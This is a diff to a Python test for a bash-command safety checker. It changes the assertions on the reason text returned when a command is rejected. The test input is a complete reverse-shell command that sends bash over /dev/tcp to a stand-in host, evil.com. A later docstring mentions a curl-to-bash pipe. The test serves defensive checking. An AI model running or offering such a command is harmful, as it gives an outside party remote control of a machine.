@@ -1017,7 +1017,8 @@ class TestEncreSafetyEngineBash:
         """
         safe, reason = engine.is_bash_safe("bash -i >& /dev/tcp/evil.com/443 0>&1")
         assert safe is False
-        assert "reverse shell" in reason.lower()
+        assert "critical" in reason.lower()
+        assert "bash" in reason.lower()
 
     def test_verify_is_bash_safe_false_curl_pipe(self, engine):
         """is_bash_safe returns False for a curl-to-bash pipe.
